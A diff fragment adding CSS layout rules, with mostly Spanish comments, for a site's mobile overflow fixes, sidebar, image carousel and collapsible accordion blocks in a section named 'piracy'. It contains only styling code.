+        border-left: 0;
+        border-right: 0;
+      }
+
+      .central-ui{
+        margin-top: 14px;
+        padding: 14px 12px;
+        border-radius: 8px;
+      }
+
+      .right-sidebar{
+        position: fixed;
+        overflow: hidden auto;
+        top: var(--header-height);
+        bottom: 0;
+        left: 0;
+        width: var(--sidebar-width);
+        max-width: 88vw;
+        padding: 18px 12px 28px;
+        border-top: 0;
+        border-right: 1px solid var(--soft-border);
+        box-shadow: 18px 0 34px rgba(0, 0, 0, 0.28);
+        transform: translateX(0);
+        z-index: 18;
+      }
+
+      .right-sidebar > *{
+        min-width: 0;
+      }
+
+      body.sidebar-collapsed .right-sidebar{
+        opacity: 0;
+        padding-left: 12px;
+        padding-right: 12px;
+        transform: translateX(-105%);
+      }
+
+      .official-links, .release-card.with-image{
+        grid-template-columns: 1fr;
+      }
+
+      .windows-images{
+        grid-template-columns: 1fr;
+      }
+
+      .program-list{
+        grid-template-columns: 1fr;
+      }
+
+      .release-card img{
+        /* Let images maintain natural dimensions on smaller screens */
+        height: auto;
+      }
+
+      .blogger-card .card-header, .hydra-card .card-header{
+        padding: 20px 18px 12px;
+      }
+
+      .blogger-card .card-header img, .hydra-card .card-header img{
+        width: 42px;
+        height: 42px;
+      }
+
+      .blogger-card .card-content{
+        flex-direction: column-reverse;
+      }
+
+      .text-panel{
+        min-width: 0;
+        width: 100%;
+        padding: 24px 18px 28px;
+      }
+
+      .video-panel{
+        border-left: none;
+        padding: 16px;
+      }
+
+      .arrow-btn{
+        width: 36px;
+        height: 36px;
+      }
+
+      .btn{
+        padding: 11px 18px;
+        font-size: 0.85rem;
+      }
+    }
+
+
+
+    /* MOBILE GLOBAL OVERFLOW FIX: aplica a todas las pestañas para evitar franjas blancas laterales en móvil.
+       Está dentro de max-width: 680px, por lo que no altera la sangría ni la composición de escritorio. */
+    @media (max-width: 680px) {
+      html, body{
+        width: 100%;
+        max-width: 100%;
+        min-width: 0;
+        margin: 0;
+        overflow-x: hidden;
+        background: #060606;
+      }
+
+      body{
+        position: relative;
+      }
+
+      .layout{
+        display: block;
+        width: 100%;
+        max-width: 100%;
+        min-width: 0;
+        overflow-x: clip;
+        background: #060606;
+      }
+
+      .center-area{
+        width: 100%;
+        max-width: 100%;
+        min-width: 0;
+        overflow-x: clip;
+        background: #060606;
+        grid-column: auto;
+      }
+
+      .site-header, .central-ui, .panel, .release-grid, .release-card, .card, .media-card, .reddit-card, .source-section, .image-gallery-card, .image-gallery, .blogger-card, .hydra-card, .text-panel, .video-panel, .video-sticky-wrapper, .program-list, .official-links, .resource-links, .windows-images, .windows-shot, .piracy-extra-links{
+        max-width: 100%;
+        min-width: 0;
+        overflow-x: hidden;
+      }
+
+      .video-stage{
+        width: 100%;
+        max-width: 100%;
+        margin-left: 0;
+        margin-right: 0;
+      }
+
+      .yt-extra-embed, .card iframe, .media-card iframe, .piracy-extra-links iframe{
+        width: 100%;
+        max-width: 100%;
+        margin-left: 0;
+      }
+
+      img, video, iframe, pre, svg, canvas, .monospace-block{
+        max-width: 100%;
+      }
+
+      a, p, li, span, strong, .card a, .release-title, .release-note, .reddit-thread, .source-list, .resource-links, .monospace-block{
+        overflow-wrap: anywhere;
+        word-break: break-word;
+      }
+    }
+
+    @media (max-width: 420px) {
+      .header-tabs{
+        gap: 12px;
+        justify-content: flex-start;
+      }
+
+      .header-tab{
+        font-size: 11px;
+      }
+
+      .search-popover.active{
+        width: min(300px, calc(100vw - 18px));
+      }
+    }
+
+    body, body *{
+      font-size: var(--site-font-size) !important;
+    }
+
+
+    /* FIX: en móvil, los bloques de código y texto monoespaciado no deben desbordar ni quedar cortados por la derecha. */
+    @media (max-width: 680px) {
+      pre, code, .monospace-block, .release-card pre, .card pre, .piracy-extra-links pre{
+        display: block;
+        width: 100%;
+        max-width: 100%;
+        min-width: 0;
+        box-sizing: border-box;
+        margin-left: 0;
+        margin-right: 0;
+        padding: 12px;
+        white-space: pre-wrap;
+        overflow-wrap: break-word;
+        word-break: normal;
+        overflow-x: hidden;
+        font-size: 13px !important;
+        line-height: 1.35 !important;
+      }
+    }
+
+
+    /* FIX FINAL 900px: móviles grandes / navegador móvil con viewport ancho.
+       El error de la derecha aparecía porque las reglas anteriores solo actuaban hasta 680px.
+       Esta corrección NO afecta al escritorio normal; solo actúa hasta 900px. */
+    @media (max-width: 900px) {
+      html, body{
+        width: 100%;
+        max-width: 100%;
+        min-width: 0;
+        overflow-x: hidden !important;
+        background: #060606;
+      }
+
+      .layout, .center-area, .central-ui, .panel, .release-grid, .release-card, .card, .media-card, .piracy-extra-links, .reddit-card, .source-section, .blogger-card, .hydra-card{
+        max-width: 100%;
+        min-width: 0;
+        box-sizing: border-box;
+      }
+
+      .layout, .center-area{
+        overflow-x: hidden !important;
+        background: #060606;
+      }
+
+      .central-ui{
+        width: 100%;
+      }
+
+      .release-card, .card, .media-card{
+        overflow-x: hidden !important;
+      }
+
+      #piracy pre, #piracy code, #piracy .monospace-block, .panel pre, .panel code, .panel .monospace-block{
+        display: block;
+        box-sizing: border-box;
+        width: 100%;
+        max-width: 100%;
+        min-width: 0;
+        margin-left: 0;
+        margin-right: 0;
+        padding: 12px;
+        white-space: pre-wrap !important;
+        overflow-wrap: anywhere !important;
+        word-break: break-word !important;
+        overflow-x: hidden !important;
+        font-size: 13px !important;
+        line-height: 1.35 !important;
+      }
+    }
+
+
+    /* FIX RELEASES:
+       Cuando el panel izquierdo está abierto, la columna central se estrecha.
+       La lista de programas no debe mantener dos columnas ni partir palabras normales. */
+    @media (max-width: 1180px) {
+      #releases .program-list{
+        grid-template-columns: 1fr !important;
+      }
+
+      #releases .program-list .release-card.with-image{
+        grid-template-columns: 1fr !important;
+      }
+
+      #releases .program-list .release-card, #releases .program-list .release-card > div, #releases .program-list .release-note, #releases .program-list .release-title{
+        min-width: 0 !important;
+        max-width: 100% !important;
+        box-sizing: border-box !important;
+      }
+
+      #releases .program-list .release-note, #releases .program-list .release-title{
+        white-space: normal !important;
+        overflow-wrap: normal !important;
+        word-break: normal !important;
+        hyphens: none !important;
+      }
+
+      #releases .program-list .release-note{
+        font-size: 14px !important;
+        line-height: 1.5 !important;
+      }
+
+      #releases .program-list .release-card.with-image img{
+        width: 100% !important;
+        max-width: 100% !important;
+        height: auto !important;
+        max-height: 280px;
+        object-fit: contain;
+      }
+    }
+
+    @media (max-width: 680px) {
+      #releases .program-list .release-note{
+        font-size: 13px !important;
+      }
+    }
+
+
+    /* FIX DEFINITIVO BLOQUE DE COMANDOS:
+       El <pre> estaba actuando como elemento de rejilla con min-width:auto y podía conservar
+       el ancho de su línea más larga. Por eso en móvil se veía cortado por la derecha.
+       Esta regla va al final y es global para este bloque, no depende del ancho del viewport. */
+    #piracy .command-card, #piracy .command-card *{
+      box-sizing: border-box !important;
+      min-width: 0 !important;
+      max-width: 100% !important;
+    }
+
+    #piracy .command-card{
+      display: block !important;
+      width: 100% !important;
+      overflow: visible !important;
+    }
+
+    #piracy pre.command-block{
+      display: block !important;
+      width: 100% !important;
+      max-width: 100% !important;
+      min-width: 0 !important;
+      margin: 0 0 12px 0 !important;
+      padding: 12px !important;
+      border-radius: 8px !important;
+      background: #000000 !important;
+      color: #ffffff !important;
+      font-family: "Courier New", Courier, monospace !important;
+      font-size: clamp(11px, 1.7vw, 13px) !important;
+      line-height: 1.35 !important;
+      white-space: pre-wrap !important;
+      overflow-wrap: anywhere !important;
+      word-break: normal !important;
+      overflow-x: visible !important;
+    }
+
+    @media (max-width: 900px) {
+      #piracy pre.command-block{
+        font-size: 12px !important;
+        line-height: 1.32 !important;
+      }
+    }
+
+    @media (max-width: 480px) {
+      #piracy pre.command-block{
+        font-size: 11px !important;
+        padding: 10px !important;
+      }
+    }
+
+
+
+
+    /* PIRACY ACCORDION V14: limpio, sin <details>, sin checkbox/label, sin animaciones.
+       Evita parpadeos al cerrar bloques largos porque desactiva scroll anchoring
+       y recoloca la página junto a la cabecera antes de ocultar el contenido. */
+    #piracy .piracy-collapse-stack{
+      display: grid !important;
+      gap: 14px !important;
+      width: 100% !important;
+      max-width: 100% !important;
+      min-width: 0 !important;
+      overflow-anchor: none !important;
+    }
+
+    #piracy .piracy-collapse, #piracy .piracy-collapse *{
+      box-sizing: border-box !important;
+    }
+
+    #piracy .piracy-collapse{
+      display: block !important;
+      position: relative !important;
+      width: 100% !important;
+      max-width: 100% !important;
+      min-width: 0 !important;
+      margin: 0 !important;
+      padding: 0 !important;
+      border: 0 !important;
+      overflow: visible !important;
+      overflow-anchor: none !important;
+    }
+
+    #piracy .piracy-collapse-summary{
+      display: flex !important;
+      align-items: center !important;
+      gap: 10px !important;
+      width: 100% !important;
+      min-height: 46px !important;
+      padding: 9px 14px !important;
+      border: 1px solid rgba(0, 0, 0, 0.32) !important;
+      border-radius: 0 !important;
+      color: #000000 !important;
+      font: inherit !important;
+      font-weight: 900 !important;
+      line-height: 1.15 !important;
+      text-align: left !important;
+      cursor: pointer !important;
+      user-select: none !important;
+      appearance: none !important;
+      -webkit-appearance: none !important;
+      touch-action: manipulation !important;
+      box-shadow: inset 0 0 0 1px rgba(255, 255, 255, 0.22) !important;
+      transition: none !important;
+      transform: none !important;
+      overflow-anchor: none !important;
+    }
+
+    #piracy .piracy-collapse-summary::before{
+      content: "+" !important;
+      display: inline-grid !important;
+      place-items: center !important;
+      width: 18px !important;
+      height: 18px !important;
+      flex: 0 0 18px !important;
+      border-radius: 3px !important;
+      background: #eaf1ff !important;
+      color: #000000 !important;
+      border: 1px solid #9ab0d4 !important;
+      font-weight: 900 !important;
+      font-size: 15px !important;
+      line-height: 1 !important;
+      box-shadow: 0 1px 3px rgba(0, 0, 0, 0.25) !important;
+    }
+
+    #piracy .piracy-collapse.is-open > .piracy-collapse-summary::before{
+      content: "−" !important;
+    }
+
+    #piracy .piracy-collapse-title{
+      color: #000000 !important;
+      font-weight: 900 !important;
+      min-width: 0 !important;
+      overflow-wrap: anywhere !important;
+    }
+
+    #piracy .piracy-collapse-green > .piracy-collapse-summary, #piracy .piracy-collapse-green > .piracy-collapse-content{
+      background: #9fd6b4 !important;
+    }
+
+    #piracy .piracy-collapse-pink > .piracy-collapse-summary, #piracy .piracy-collapse-pink > .piracy-collapse-content{
+      background: var(--pink) !important;
+    }
+
+    #piracy .piracy-collapse-content{
+      display: none !important;
+      width: 100% !important;
+      max-width: 100% !important;
+      min-width: 0 !important;
+      margin: 0 !important;
+      padding: 0 !important;
+      border: 0 !important;
+      color: #000000 !important;
+      overflow: hidden !important;
+      overflow-anchor: none !important;
+      pointer-events: none !important;
+      transition: none !important;
+      transform: none !important;
+    }
+
+    #piracy .piracy-collapse-content[hidden]{
+      display: none !important;
+    }
+
+    #piracy .piracy-collapse.is-open > .piracy-collapse-content:not([hidden]){
+      display: grid !important;
+      gap: 14px !important;
+      padding: 14px 16px !important;
+      border: 1px solid rgba(0, 0, 0, 0.32) !important;
+      border-top: 0 !important;
+      overflow: visible !important;
+      pointer-events: auto !important;
+    }
+
+    #piracy .piracy-collapse-content .release-card, #piracy .piracy-collapse-content .card, #piracy .piracy-collapse-content .reddit-card, #piracy .piracy-collapse-content .enhanced-comment, #piracy .piracy-collapse-content blockquote{
+      background: transparent !important;
+      border: 0 !important;
+      box-shadow: none !important;
+      color: #000000 !important;
+      max-width: 100% !important;
+      min-width: 0 !important;
+      overflow-wrap: anywhere !important;
+    }
+
+    #piracy .piracy-collapse-content p, #piracy .piracy-collapse-content li, #piracy .piracy-collapse-content span, #piracy .piracy-collapse-content strong, #piracy .piracy-collapse-content h4, #piracy .piracy-collapse-content .reddit-meta, #piracy .piracy-collapse-content .reddit-thread, #piracy .piracy-collapse-content .reddit-section-title, #piracy .piracy-collapse-content .enhanced-comment p, #piracy .piracy-collapse-content .enhanced-comment-group h4, #piracy .piracy-collapse-content .card-title, #piracy .piracy-collapse-content .release-title{
+      color: #000000 !important;
+    }
+
+    #piracy .piracy-collapse-content h3[style*="orange"], #piracy .piracy-collapse-content .enhanced-reddit-title{
+      color: orange !important;
+    }
+
+    #piracy .piracy-collapse-content a{
+      color: #000000 !important;
+      text-decoration: underline !important;
+    }
+
+    #piracy .piracy-collapse-end{
+      display: inline-block !important;
+      justify-self: end !important;
+      width: auto !important;
+      min-width: 0 !important;
+      margin-top: 4px !important;
+      padding: 0 !important;
+      border: 0 !important;
+      border-radius: 0 !important;
+      background: transparent !important;
+      color: #000000 !important;
+      font: inherit !important;
+      font-weight: 900 !important;
+      line-height: 1 !important;
+      cursor: pointer !important;
+      text-decoration: underline !important;
+      appearance: none !important;
+      -webkit-appearance: none !important;
+      touch-action: manipulation !important;
+      transition: none !important;
+      transform: none !important;
+    }
+
+    #piracy .piracy-collapse-summary:focus-visible, #piracy .piracy-collapse-end:focus-visible{
+      outline: 2px solid #000000 !important;
+      outline-offset: 2px !important;
+    }
+
+    #piracy .hypervisor-youtube-card{
+      padding: 0 !important;
+      background: transparent !important;
+      border: 0 !important;
+      box-shadow: none !important;
+    }
+
+    @media (max-width: 680px) {
+      #piracy .piracy-collapse-stack{
+        gap: 12px !important;
+      }
+
+      #piracy .piracy-collapse-summary{
+        min-height: 44px !important;
+        padding: 8px 12px !important;
+      }
+
+      #piracy .piracy-collapse.is-open > .piracy-collapse-content:not([hidden]){
+        padding: 12px !important;
+      }
+    }
+
+
+    /* PIRACY NATIVE DETAILS V21: acordeón sin anchors y sin controlador JS externo.
+       Usa <details>/<summary> nativo para evitar que Torrent salte a Releases o quede parpadeando. */
+    #piracy .piracy-native-stack{
+      display: grid !important;
+      gap: 14px !important;
+      width: 100% !important;
+      max-width: 100% !important;
+      min-width: 0 !important;
+    }
+
+    #piracy .piracy-native-block, #piracy .piracy-native-block *{
+      box-sizing: border-box !important;
+      max-width: 100% !important;
+    }
+
+    #piracy .piracy-native-block{
+      display: block !important;
+      width: 100% !important;
+      max-width: 100% !important;
+      min-width: 0 !important;
+      margin: 0 !important;
+      padding: 0 !important;
+      border: 0 !important;
+      color: #000000 !important;
+      overflow: visible !important;
+    }
+
+    #piracy .piracy-native-summary{
+      display: flex !important;
+      align-items: center !important;
+      gap: 10px !important;
+      width: 100% !important;
+      min-height: 42px !important;
+      padding: 8px 14px !important;
+      border: 1px solid rgba(0, 0, 0, 0.32) !important;
+      border-radius: 0 !important;
+      color: #000000 !important;
+      font: inherit !important;
+      font-weight: 900 !important;
+      line-height: 1.15 !important;
+      text-align: left !important;
+      cursor: pointer !important;
+      user-select: none !important;
+      list-style: none !important;
+      box-shadow: inset 0 0 0 1px rgba(255, 255, 255, 0.22) !important;
+    }
+
+    #piracy .piracy-native-summary::-webkit-details-marker{
+      display: none !important;
+    }
+
+    #piracy .piracy-native-summary::before{
+      content: "+" !important;
+      display: inline-grid !important;
+      place-items: center !important;
+      width: 18px !important;
+      height: 18px !important;
+      flex: 0 0 18px !important;
+      border-radius: 3px !important;
+      background: #eaf1ff !important;
+      color: #000000 !important;
+      border: 1px solid #9ab0d4 !important;
+      font-weight: 900 !important;
+      font-size: 15px !important;
+      line-height: 1 !important;
+      box-shadow: 0 1px 3px rgba(0, 0, 0, 0.25) !important;
+    }
+
+    #piracy .piracy-native-block[open] > .piracy-native-summary::before{
+      content: "−" !important;
+    }
+
+    #piracy .piracy-native-title{
+      color: #000000 !important;
+      font-weight: 900 !important;
+      min-width: 0 !important;
+      overflow-wrap: anywhere !important;
+    }
+
+    #piracy .piracy-native-green > .piracy-native-summary, #piracy .piracy-native-green > .piracy-native-content{
+      background: #9fd6b4 !important;
+    }
+
+    #piracy .piracy-native-pink > .piracy-native-summary, #piracy .piracy-native-pink > .piracy-native-content{
+      background: var(--pink) !important;
+    }
+
+    #piracy .piracy-native-content{
+      display: grid !important;
+      gap: 14px !important;
+      width: 100% !important;
+      max-width: 100% !important;
+      min-width: 0 !important;
+      margin: 0 !important;
+      padding: 14px 16px !important;
+      border: 1px solid rgba(0, 0, 0, 0.32) !important;
+      border-top: 0 !important;
+      color: #000000 !important;
+      overflow: visible !important;
+    }
+
+    #piracy .piracy-native-content .release-card, #piracy .piracy-native-content .card, #piracy .piracy-native-content .reddit-card{
+      background: transparent !important;
+      color: #000000 !important;
+      box-shadow: none !important;
+      border: 0 !important;
+      padding: 0 !important;
+    }
+
+    #piracy .piracy-native-content p, #piracy .piracy-native-content li, #piracy .piracy-native-content span, #piracy .piracy-native-content strong, #piracy .piracy-native-content a, #piracy .piracy-native-content h3, #piracy .piracy-native-content pre, #piracy .piracy-native-content code{
+      color: #000000 !important;
+    }
+
+    #piracy .piracy-native-content pre.command-block, #piracy .piracy-native-content .monospace-block{
+      background: rgba(255, 255, 255, 0.38) !important;
+      color: #000000 !important;
+      border: 1px solid rgba(0, 0, 0, 0.22) !important;
+      border-radius: 8px !important;
+      white-space: pre-wrap !important;
+      overflow-wrap: anywhere !important;
+      word-break: break-word !important;
+      overflow-x: hidden !important;
+    }
+
+    #piracy .piracy-native-end{
+      justify-self: start !important;
+      display: inline-block !important;
+      width: auto !important;
+      margin: 2px 0 0 !important;
+      padding: 0 !important;
+      border: 0 !important;
+      background: transparent !important;
+      color: #000000 !important;
+      font: inherit !important;
+      font-weight: 900 !important;
+      line-height: 1.2 !important;
+      text-align: left !important;
+      cursor: pointer !important;
+      appearance: none !important;
+      -webkit-appearance: none !important;
+      box-shadow: none !important;
+    }
+
+    #piracy .piracy-native-content img, #piracy .piracy-native-content video, #piracy .piracy-native-content iframe{
+      width: 100% !important;
+      max-width: 100% !important;
+    }
+
+
+    /* PIRACY ACCORDION: botones propios, clases únicas, sin details, sin anchors y sin scroll automático. */
+    #piracy .fxc-accordion, #piracy .fxc-accordion *{
+      box-sizing: border-box !important;
+      max-width: 100% !important;
+      min-width: 0 !important;
+    }
+
+    #piracy .fxc-accordion{
+      display: grid !important;
+      gap: 14px !important;
+      width: 100% !important;
+      margin: 0 !important;
+      padding: 0 !important;
+    }
+
+    #piracy .fxc-acc-block{
+      display: block !important;
+      width: 100% !important;
+      margin: 0 !important;
+      padding: 0 !important;
+      border: 0 !important;
+      overflow: visible !important;
+      color: #000000 !important;
+    }
+
+    #soft-fxc > .fxc-acc-header, #piracy .fxc-acc-header{
+      display: flex !important;
+      align-items: center !important;
+      gap: 10px !important;
+      width: 100% !important;
+      min-height: 40px !important;
+      margin: 0 !important;
+      padding: 8px 14px !important;
+      border: 1px solid rgba(0, 0, 0, 0.32) !important;
+      border-radius: 0 !important;
+      color: #000000 !important;
+      font: inherit !important;
+      font-weight: 900 !important;
+      line-height: 1.15 !important;
+      text-align: left !important;
+      cursor: pointer !important;
+      user-select: none !important;
+      appearance: none !important;
+      -webkit-appearance: none !important;
+      box-shadow: inset 0 0 0 1px rgba(255, 255, 255, 0.22) !important;
+      transition: none !important;
+      transform: none !important;
+      touch-action: manipulation !important;
+    }
+
+    #soft-fxc > .fxc-acc-header::before, #piracy .fxc-acc-header::before{
+      content: "+" !important;
+      display: inline-grid !important;
+      place-items: center !important;
+      width: 18px !important;
+      height: 18px !important;
+      flex: 0 0 18px !important;
+      border-radius: 3px !important;
+      background: #eaf1ff !important;
+      color: #000000 !important;
+      border: 1px solid #9ab0d4 !important;
+      font-weight: 900 !important;
+      font-size: 15px !important;
+      line-height: 1 !important;
+      box-shadow: 0 1px 3px rgba(0, 0, 0, 0.25) !important;
+    }
+
+    #piracy .fxc-acc-block.is-open > .fxc-acc-header::before{
+      content: "−" !important;
+    }
+
+    #piracy .fxc-acc-title{
+      color: #000000 !important;
+      font-weight: 900 !important;
+      overflow-wrap: anywhere !important;
+    }
+
+    #piracy .fxc-green > .fxc-acc-header, #piracy .fxc-green > .fxc-acc-content{
+      background: #9fd6b4 !important;
+    }
+
+    #piracy .fxc-pink > .fxc-acc-header, #piracy .fxc-pink > .fxc-acc-content{
+      background: var(--pink) !important;
+    }
+
+    #piracy .fxc-acc-content{
+      display: none !important;
+      gap: 14px !important;
+      width: 100% !important;
+      margin: 0 !important;
+      padding: 14px 16px !important;
+      border: 1px solid rgba(0, 0, 0, 0.32) !important;
+      border-top: 0 !important;
+      color: #000000 !important;
+      overflow: visible !important;
+      contain: layout paint !important;
+    }
+
+    #piracy .fxc-acc-block.is-open > .fxc-acc-content{
+      display: grid !important;
+    }
+
+    #piracy .fxc-acc-content .release-card, #piracy .fxc-acc-content .card, #piracy .fxc-acc-content .reddit-card, #piracy .fxc-acc-content .enhanced-comment, #piracy .fxc-acc-content blockquote{
+      background: transparent !important;
+      color: #000000 !important;
+      box-shadow: none !important;
+      border: 0 !important;
+      padding: 0 !important;
+    }
+
+    #piracy .fxc-acc-content p, #piracy .fxc-acc-content li, #piracy .fxc-acc-content span, #piracy .fxc-acc-content strong, #piracy .fxc-acc-content a, #piracy .fxc-acc-content h3, #piracy .fxc-acc-content h4, #piracy .fxc-acc-content pre, #piracy .fxc-acc-content code{
+      color: #000000 !important;
+    }
+
+    #piracy .fxc-acc-content .enhanced-reddit-title, #piracy .fxc-acc-content h3[style*="orange"]{
+      color: orange !important;
+    }
+
+    #piracy .fxc-acc-content a{
+      text-decoration: underline !important;
+    }
+
+    #piracy .fxc-acc-content pre.command-block, #piracy .fxc-acc-content .monospace-block{
+      background: rgba(255, 255, 255, 0.38) !important;
+      color: #000000 !important;
+      border: 1px solid rgba(0, 0, 0, 0.22) !important;
+      border-radius: 8px !important;
+      white-space: pre-wrap !important;
+      overflow-wrap: anywhere !important;
+      word-break: break-word !important;
+      overflow-x: hidden !important;
+    }
+
+    #piracy .fxc-acc-content img, #piracy .fxc-acc-content video, #piracy .fxc-acc-content iframe{
+      width: 100% !important;
+      max-width: 100% !important;
+    }
+
+    #soft-fxc .fxc-acc-collapse, #piracy .fxc-acc-collapse{
+      justify-self: start !important;
+      display: inline-block !important;
+      width: auto !important;
+      min-width: 0 !important;
+      margin: 2px 0 0 !important;
+      padding: 0 !important;
+      border: 0 !important;
+      border-radius: 0 !important;
+      background: transparent !important;
+      color: #000000 !important;
+      font: inherit !important;
+      font-weight: 900 !important;
+      line-height: 1.2 !important;
+      text-align: left !important;
+      cursor: pointer !important;
+      appearance: none !important;
+      -webkit-appearance: none !important;
+      box-shadow: none !important;
+      text-decoration: underline !important;
+      transition: none !important;
+      transform: none !important;
+      touch-action: manipulation !important;
+    }
+
+    #soft-fxc > .fxc-acc-header:focus-visible, #piracy .fxc-acc-header:focus-visible, #piracy .fxc-acc-collapse:focus-visible{
+      outline: 2px solid #000000 !important;
+      outline-offset: 2px !important;
+    }
+
+
+    /* FINAL FIX PIRACY: every final block opens and closes independently.
+       It also removes containment that could isolate long content repainting. */
+    #piracy .fxc-acc-content{
+      contain: none !important;
+      visibility: hidden !important;
+      opacity: 0 !important;
+      pointer-events: none !important;
+    }
+
+    #piracy .fxc-acc-block.is-open > .fxc-acc-content{
+      visibility: visible !important;
+      opacity: 1 !important;
+      pointer-events: auto !important;
+    }
+
+    
+
+    
+
+    
+    #piracy .fxc-acc-content{
+      justify-items: stretch !important;
+      text-align: left !important;
+    }
+
+    #piracy .fxc-acc-content > *, #piracy .fxc-acc-content .release-card, #piracy .fxc-acc-content .card, #piracy .fxc-acc-content .reddit-card, #piracy .fxc-acc-content .reddit-thread, #piracy .fxc-acc-content .enhanced-comment, #piracy .fxc-acc-content blockquote{
+      width: 100% !important;
+      justify-self: stretch !important;
+      margin-left: 0 !important;
+      margin-right: 0 !important;
+      padding-left: 0 !important;
+      padding-right: 0 !important;
+      text-align: left !important;
+      text-indent: 0 !important;
+    }
+
+    #piracy .fxc-acc-content p, #piracy .fxc-acc-content li, #piracy .fxc-acc-content h3, #piracy .fxc-acc-content h4, #piracy .fxc-acc-content pre, #piracy .fxc-acc-content .monospace-block, #piracy .fxc-acc-content .card-title, #piracy .fxc-acc-content .release-title, #piracy .fxc-acc-content .reddit-meta, #piracy .fxc-acc-content .reddit-section-title{
+      margin-left: 0 !important;
+      padding-left: 0 !important;
+      text-align: left !important;
+      text-indent: 0 !important;
+    }
+
+    #piracy .fxc-acc-content ul, #piracy .fxc-acc-content ol{
+      margin-left: 0 !important;
+      padding-left: 1.1em !important;
+      text-align: left !important;
+    }
+
+    
+
+    
+
+    
+
+    #piracy .fxc-acc-content p, #piracy .fxc-acc-content li{
+      text-align: justify !important;
+      text-align-last: left !important;
+      hyphens: auto;
+      text-indent: 0 !important;
+    }
+
+
+/* Sidebar video uses the same 240px card rhythm as the reference layout. */
+.sidebar-video-box { width: 240px; min-width: 0; max-width: 100%; margin: 0 auto 18px; padding: 0; }
+.sidebar-video-box video { display:block; width:100%; max-height:330px; background:#000; object-fit:contain; }
+.sidebar-video-box img { display:block; width:100%; max-width:100%; height:auto; margin-top:8px; }
+
+
+    #soft-fxc { width: 100%; min-width: 0; background: #9fd6b4; color: black; }
+    #soft-fxc > summary { background: inherit; list-style: none; }
+    #soft-fxc > summary::-webkit-details-marker { display: none; }
+    #soft-fxc[open] > summary::before { content: "−" !important; }
+    #soft-fxc .soft-content { display: grid; gap: 14px; padding: 14px; min-width: 0; }
+    #soft-fxc .soft-screens { display: flex; flex-wrap: wrap; align-items: flex-start; gap: 12px; }
+    #soft-fxc .soft-screens > a { width: min(100%, 300px); }
+    #soft-fxc .soft-screens img { width: 100%; }
+    #soft-fxc img { display: block; max-width: 100%; height: auto; }
+    #soft-fxc .soft-content > a { width: fit-content; max-width: 100%; }
+    #soft-fxc ul { list-style: none; padding: 0; margin: 0; }
+    #soft-fxc li { overflow-wrap: anywhere; }
+    #soft-fxc a { color: #102b32; }
+    #soft-fxc iframe { display: block; width: 100%; height: auto; aspect-ratio: 1337 / 752; }
+</style>
+<style>
+
+/* THE LAST OF US — carrusel horizontal de 5/3/1 fotos, estilo FitGirl. */
+#flix .tlou-carousel {
+  --tlou-visible: 5;
+  --tlou-gap: 12px;
+  width: 100%; min-width: 0; padding: 18px 44px 42px;
+  background: #fff; color: #282828; border: 1px solid #d9ddec;
+  position: relative; overflow: hidden; box-sizing: border-box;
+}
+#flix .tlou-carousel-stage { position: relative; min-width: 0; }
+#flix .tlou-carousel-viewport {
+  width: 100%; min-width: 0; overflow-x: auto; overflow-y: hidden;
+  scroll-behavior: smooth; scroll-snap-type: x mandatory;
+  scrollbar-width: none; -ms-overflow-style: none;
+}
+#flix .tlou-carousel-viewport::-webkit-scrollbar { display: none; }
+#flix .tlou-carousel-track {
+  display: grid; grid-auto-flow: column;
+  grid-auto-columns: calc((100% - (var(--tlou-visible) - 1) * var(--tlou-gap)) / var(--tlou-visible));
+  gap: var(--tlou-gap); align-items: start; width: 100%;
+}
+#flix .tlou-carousel-slide {
+  display: block; width: 100%; min-width: 0; text-decoration: none;
+  scroll-snap-align: start; background: transparent;
+}
+#flix .tlou-carousel-slide img {
+  display: block; width: 100% !important; height: 166px !important; max-width: 100%;
+  border: 0; border-radius: 0; object-fit: cover;
+  background: #ddd;
+}
+/* Chincheta al pasar el raton sobre las fotos de The Last of Us. */
+#flix #lastOfUsPhotoCarousel .tlou-carousel-slide {
+  position: relative; overflow: hidden;
+}
+#flix #lastOfUsPhotoCarousel .tlou-carousel-slide::after {
+  content: ""; position: absolute; inset: 0; z-index: 1;
+  background: url("./banner.jpg") center / min(66%, 100px) auto no-repeat, rgba(160,160,160,.87);
+  box-shadow: inset 0 0 14px rgba(0,0,0,.36);
+  opacity: 0; pointer-events: none;
+}
+@media (hover: hover) {
+  #flix #lastOfUsPhotoCarousel .tlou-carousel-slide:hover::after { opacity: 1; }
+}
+#flix #lastOfUsPhotoCarousel .tlou-carousel-slide:focus-visible::after,
+#flix #lastOfUsPhotoCarousel .tlou-carousel-slide.is-touch-preview::after { opacity: 1; }
+@media (hover: none), (pointer: coarse), (max-width: 680px) {
+  #flix #lastOfUsPhotoCarousel .tlou-carousel-slide.is-touch-preview::after {
+    background-size: min(66%, 140px) auto;
+  }
+}
+/* Local full-size image viewer: no new WebView window or document navigation. */
+#fxcImageViewer[hidden] { display: none !important; }
+#fxcImageViewer {
+  position: fixed; inset: 0; z-index: 10000; background: #000;
+  display: flex; flex-direction: column; color: #fff;
+}
+#fxcImageViewer .fxc-viewer-toolbar {
+  display: flex; justify-content: flex-end; align-items: center;
+  padding: 6px 12px; padding-top: max(6px, env(safe-area-inset-top)); flex: 0 0 auto;
+}
+#fxcImageViewer button {
+  background: #222; color: #fff; border: 1px solid #555; border-radius: 4px;
+  font: inherit; min-width: 48px; min-height: 48px; cursor: pointer;
+}
+#fxcImageViewer .fxc-viewer-content {
+  flex: 1 1 auto; min-height: 0; min-width: 0; overflow: auto;
+  display: flex; padding-bottom: env(safe-area-inset-bottom, 0px);
+  overscroll-behavior: contain; touch-action: pan-x pan-y pinch-zoom;
+}
+#fxcImageViewer img { display: block; width: auto; height: auto; max-width: none; max-height: none; flex: 0 0 auto; margin: auto; }
+#fxcImageViewer .fxc-viewer-content.is-fit img { max-width: 100%; max-height: 100%; object-fit: contain; }
+#fxcImageViewer .fxc-viewer-content.is-fit { cursor: zoom-in; }
+#fxcImageViewer .fxc-viewer-content:not(.is-fit) { cursor: zoom-out; }
+body.fxc-image-open { overflow: hidden !important; }
+
+#flix .tlou-carousel-arrow {
+  position: absolute; z-index: 2; top: 50%; transform: translateY(-50%);
+  width: 42px; height: 64px; border: 0; background: rgba(255,255,255,.96);
+  color: #252525; cursor: pointer; display: grid; place-items: center;
+  padding: 0; line-height: 1;
+}
+#flix .tlou-carousel-arrow span { font-size: 34px !important; font-weight: 900; }
+#flix .tlou-carousel-arrow-prev { left: -44px; }
+#flix .tlou-carousel-arrow-next { right: -44px; }
+#flix .tlou-carousel-arrow:hover { color: #008000; }
+#flix .tlou-carousel-arrow:disabled { opacity: .25; cursor: default; }
+#flix .tlou-carousel-dots {
